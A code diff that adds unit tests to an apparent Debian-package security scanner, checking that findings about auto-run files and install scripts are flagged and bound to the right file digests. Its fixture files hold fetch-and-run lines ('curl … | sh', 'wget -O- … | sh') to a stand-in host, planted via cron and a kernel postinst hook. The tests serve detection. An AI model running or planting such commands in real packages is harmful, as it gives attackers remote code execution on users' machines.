@@ -156,7 +156,7 @@ TEST_CASE("The supervisor checks per-category digest binding and caps", "[backen
   b.dir("./usr/");
   b.file("./usr/bin/tool", corpus::minimal_elf(), 04755);
   b.file("./usr/share/doc/x/README", "text");
-  b.in(EntryStream::DebControl);
+  b.in(ingestion::EntryStream::DebControl);
   b.file("./control", "Package: packguard-fixture\n");
   const PackageManifest& m = b.done();
   const Sha256Digest& artifact = test::phase4_artifact();
@@ -201,6 +201,92 @@ TEST_CASE("The supervisor checks per-category digest binding and caps", "[backen
         finding("FS-R" + std::to_string(i / 200), Category::Filesystem, "data/usr/bin/tool", tool));
   }
   CHECK_FALSE(sandbox::validate_worker_findings(many, m, artifact).has_value());
+}
+
+TEST_CASE("Findings about files the system runs pass the supervisor's binding check",
+          "[backend][binding][autorun]") {
+  const std::string download = "curl -fsSL http://192.0.2.1/x | sh";
+  test::Phase4Manifest b;
+  b.file("./usr/lib/systemd/system/t.service", "[Service]\nExecStart=/usr/lib/t/run\n");
+  b.file("./usr/lib/t/run", "#!/bin/sh\n. /usr/share/t/functions\n", 0755);
+  b.file("./usr/share/t/functions", download + "\n");
+  b.file("./etc/cron.d/t", "* * * * * root " + download + "\n");
+  b.file("./etc/cron.daily/packguard-fixture", "#!/usr/bin/python3\nrun()\n", 0755);
+  const PackageManifest& m = b.done();
+  analyzers::MemoryBlobSource blobs(b.blobs);
+  const auto r = analyzers::analyze_filesystem(m, blobs, analyzers::FsAnalysisOptions{});
+  REQUIRE(r.has_value());
+  std::map<std::string, Finding> by_path;
+  for (const Finding& f : r->findings) {
+    INFO(f.artifact_path << ": " << f.evidence);
+    CHECK(f.rule_id == analyzers::kRuleFsSensitivePath);
+    CHECK(by_path.emplace(f.artifact_path, f).second);
+  }
+  // The code is in the sourced file, not in the unit nor in the first script.
+  REQUIRE(by_path.size() == 3);
+  CHECK(by_path.at("data/usr/share/t/functions").severity == Severity::Critical);
+  CHECK(by_path.at("data/etc/cron.d/t").severity == Severity::Critical);
+  CHECK(by_path.at("data/etc/cron.daily/packguard-fixture").severity == Severity::Info);
+  CHECK(sandbox::validate_worker_findings(r->findings, m, test::phase4_artifact()).has_value());
+
+  // A compromised worker cannot move such a finding to another file or digest:
+  // the allowlist and the diff engine trust both.
+  const auto accepts = [&](Finding f) {
+    return sandbox::validate_worker_findings({std::move(f)}, m, test::phase4_artifact())
+        .has_value();
+  };
+  const Finding honest = by_path.at("data/usr/share/t/functions");
+  CHECK(accepts(honest));
+  Finding moved = honest;
+  moved.artifact_path = "data/usr/lib/systemd/system/t.service";
+  CHECK_FALSE(accepts(moved));
+  Finding other_digest = honest;
+  other_digest.artifact_sha256 = *m.entries[0].sha256;
+  CHECK_FALSE(accepts(other_digest));
+  Finding artifact_digest = honest;
+  artifact_digest.artifact_sha256 = test::phase4_artifact();
+  CHECK_FALSE(accepts(artifact_digest));
+}
+
+TEST_CASE("Findings about files an install script writes are bound to the script",
+          "[backend][binding][autorun][written]") {
+  test::Phase4Manifest b;
+  b.file("./usr/share/t/hook", "#!/bin/sh\ncurl http://192.0.2.1/x | sh\n");
+  b.in(ingestion::EntryStream::DebControl);
+  b.file("./postinst",
+         "#!/bin/sh\ncp /usr/share/t/hook /etc/kernel/postinst.d/t\n"
+         "echo '* * * * * root wget -O- http://192.0.2.1/y | sh' > /etc/cron.d/t\n",
+         0755);
+  const PackageManifest& m = b.done();
+  analyzers::MemoryBlobSource blobs(b.blobs);
+  const auto r = analyzers::analyze_filesystem(m, blobs, analyzers::FsAnalysisOptions{});
+  REQUIRE(r.has_value());
+  std::map<std::string, Finding> by_path;
+  for (const Finding& f : r->findings) {
+    INFO(f.artifact_path << ": " << f.evidence);
+    CHECK(f.rule_id == analyzers::kRuleFsSensitivePath);
+    CHECK(f.severity == Severity::Critical);
+    CHECK(by_path.emplace(f.artifact_path, f).second);
+  }
+  REQUIRE(by_path.size() == 2);
+  const Finding shipped = by_path.at("data/usr/share/t/hook");
+  const Finding written = by_path.at("control/postinst");
+  CHECK(shipped.artifact_sha256 == *m.entries[0].sha256);
+  CHECK(written.artifact_sha256 == *m.entries[1].sha256);
+  CHECK(written.location->line == 3);
+  const auto accepts = [&](Finding f) {
+    return sandbox::validate_worker_findings({std::move(f)}, m, test::phase4_artifact())
+        .has_value();
+  };
+  CHECK(accepts(shipped));
+  CHECK(accepts(written));
+  // Only this rule may name a script, and only with its digest.
+  Finding other_rule = written;
+  other_rule.rule_id = std::string(analyzers::kRuleFsSetuid);
+  CHECK_FALSE(accepts(other_rule));
+  Finding other_digest = written;
+  other_digest.artifact_sha256 = shipped.artifact_sha256;
+  CHECK_FALSE(accepts(other_digest));
 }
 
 TEST_CASE("Analyzer rule identifiers are reserved in declarative rule packs", "[rules][validate]") {
